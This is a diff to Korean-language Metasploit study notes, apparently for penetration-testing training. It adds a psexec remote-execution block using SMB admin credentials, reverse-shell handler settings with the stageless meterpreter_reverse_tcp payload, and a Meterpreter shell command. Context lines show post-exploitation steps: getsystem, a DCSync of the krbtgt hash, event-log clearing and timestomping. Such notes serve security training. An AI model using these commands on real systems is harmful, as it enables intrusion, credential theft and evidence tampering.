@@ -63,6 +63,9 @@ run / exploit                       # 실행
 exploit -j                          # 백그라운드로 실행 (핸들러 등)
 back                                 # 현재 모듈에서 빠져나가기
 ```
+`RHOSTS`는 대상 주소이고 `RPORT`는 대상 서비스 포트다.   
+리버스 페이로드의 `LHOST`와 `LPORT`는 대상이 다시 연결할 공격 머신의 주소와 포트다.   
+`search` 결과의 번호는 바뀔 수 있으므로 `use`에는 모듈의 전체 경로를 사용한다.  
 
 ---
 
@@ -90,7 +93,20 @@ set rhosts <대역>
 set ports 1-1000
 run
 ```
+### SMB 관리자 자격증명이 있을 때 — psexec
 
+```bash
+use exploit/windows/smb/psexec
+set RHOSTS <IP>
+set SMBUser <사용자>
+set SMBPass <비밀번호>
+set LHOST <칼리IP>
+show options
+run
+```
+
+이 모듈은 유효한 관리자 자격증명이나 해시로 원격 실행한다.  
+`exploit/windows/smb/ms17_010_psexec`와는 다른 모듈이다.  
 ---
 
 ## 4. exploit/multi/handler — 리버스쉘 리스너
@@ -99,7 +115,7 @@ msfvenom으로 만든 페이로드를 실행시켰을 때 받는 쪽.
 
 ```bash
 use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp   # msfvenom과 동일한 페이로드로 맞출 것
+set payload windows/x64/meterpreter_reverse_tcp   # msfvenom과 동일한 페이로드로 맞출 것
 set LHOST <칼리IP>
 set LPORT 4444
 set ExitOnSession false            # 세션 하나 받아도 리스너 계속 대기 (다수 타겟 노릴 때)
@@ -159,6 +175,7 @@ proxychains nmap ...               # 09_피버팅_터널링에서 다루었던 n
 ```bash
 getuid                             # 현재 권한 확인
 sysinfo                            # OS/아키텍처 확인
+shell                              # Meterpreter에서 대상 OS의 기본 셸 실행
 getsystem                          # 알려진 로컬 privesc 기법 자동 시도 (Windows)
 
 # 프로세스 이동 (안정성/권한 확보 목적)
@@ -179,6 +196,8 @@ dcsync_ntlm krbtgt                  # kiwi — DCSync로 특정 계정 해시 �
 clearev                             # 이벤트 로그 삭제 (Windows)
 timestomp <파일>                    # 파일 타임스탬프 조작
 ```
+`meterpreter >`에서는 Meterpreter 명령을 사용한다.  
+`shell` 실행 후 `C:\...>`가 보이면 CMD, `PS C:\...>`가 보이면 PowerShell 명령을 사용한다.  
 
 ---
 
@@ -190,7 +209,7 @@ timestomp <파일>                    # 파일 타임스탬프 조작
 # handler.rc 예시
 cat > handler.rc << 'EOF'
 use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp
+set payload windows/x64/meterpreter_reverse_tcp
 set LHOST <칼리IP>
 set LPORT 4444
 set ExitOnSession false
@@ -202,5 +221,5 @@ msfconsole -r handler.rc            # 콘솔 시작하면서 바로 실행
 resource handler.rc
 
 # 커맨드라인에서 원라이너로 (스크립트 파일 없이)
-msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST <칼리IP>; set LPORT 4444; exploit -j"
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter_reverse_tcp; set LHOST <칼리IP>; set LPORT 4444; exploit -j"
 ```
